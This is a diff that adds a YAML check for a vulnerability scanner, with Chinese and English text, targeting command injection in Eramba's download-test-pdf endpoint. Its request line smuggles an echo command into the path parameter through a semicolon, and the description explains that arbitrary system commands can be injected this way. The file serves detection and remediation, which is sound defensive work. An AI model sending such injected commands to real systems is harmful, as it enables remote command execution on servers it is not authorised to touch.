@@ -1,0 +1,77 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0482
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: /settings/download-test-pdf?path=echo%20TSSEramba12345%3B
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 在 path 参数注入 echo 标记命令，验证 PDF 下载测试接口是否拼接执行系统命令
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: TSSEramba12345
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-78
+CvssScore: "9.8"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - rce
+TagStatus: auto
+TagSource: auto
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Eramba download-test-pdf 任意命令执行
+    Description: |-
+      Eramba（Enterprise and Community edition <= 3.19.1）的 /settings/download-test-pdf 接口把
+      path 参数直接拼进 wkhtmltopdf 命令执行，攻击者可借分号注入任意系统命令，命令输出随 500 错误页回显。
+      （**命令回显判定**）：GET /settings/download-test-pdf?path=echo%20TSSEramba12345%3B 后，
+      响应体（knp_snappy 错误页的 stdout/command 段）出现标记串即判定命令拼接执行成立。
+      已知边界：需要目标存在该测试端点且命令输出会回显到错误页；带登录强校验的部署不会命中（语料请求
+      携带了会话 Cookie，未认证可达性以实测为准）；echo 为只读命令，不做任何变更。
+    Solution: 升级 Eramba 到 3.19.2 及以上；对 path 参数做白名单校验并禁止分号/管道等元字符；该端点仅限管理员会话访问。
+    AffectedProducts: Eramba Enterprise / Community edition <= 3.19.1
+  en:
+    Name: Eramba download-test-pdf Arbitrary Command Execution
+    Description: |-
+      The /settings/download-test-pdf endpoint of Eramba (Enterprise and Community edition
+      <= 3.19.1) concatenates the path parameter into the wkhtmltopdf command; attackers can inject arbitrary
+      system commands via a semicolon, with output echoed back in the 500 error page.
+      Judgment basis (**command echo judgment**): after GET /settings/download-test-pdf?path=echo%20TSSEramba12345%3B,
+      the marker string appears in the response body (stdout/command section of the knp_snappy error page).
+      Known limitations: requires the test endpoint to exist and echo command output; deployments enforcing
+      login will not match (the corpus request carried session cookies); echo is a read-only command.
+    Solution: Upgrade Eramba to 3.19.2 or later; validate the path parameter against a whitelist and forbid metacharacters such as semicolons/pipes; restrict this endpoint to administrator sessions.
+    AffectedProducts: Eramba Enterprise / Community edition <= 3.19.1
+PocType: yaml
+AddTime: 2026-09-28T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
